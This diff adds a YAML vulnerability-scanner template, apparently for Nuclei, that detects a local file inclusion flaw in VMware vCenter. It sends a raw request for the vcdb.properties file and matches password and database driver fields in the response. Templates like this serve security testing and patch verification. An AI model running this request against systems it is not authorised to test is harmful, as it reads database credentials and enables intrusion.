@@ -1,0 +1,29 @@
+id: vmware-vcenter-lfi
+info:
+  name: VMware vCenter - Local File Inclusion
+  severity: high
+  tags:
+  - vmware
+  - lfi
+  - vcenter
+  - vuln
+requests:
+- raw:
+  - 'GET /eam/vib?id={{path}}\vcdb.properties HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - (?m)^(driver|dbtype|password(\.encrypted)?)\s=
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - vmware
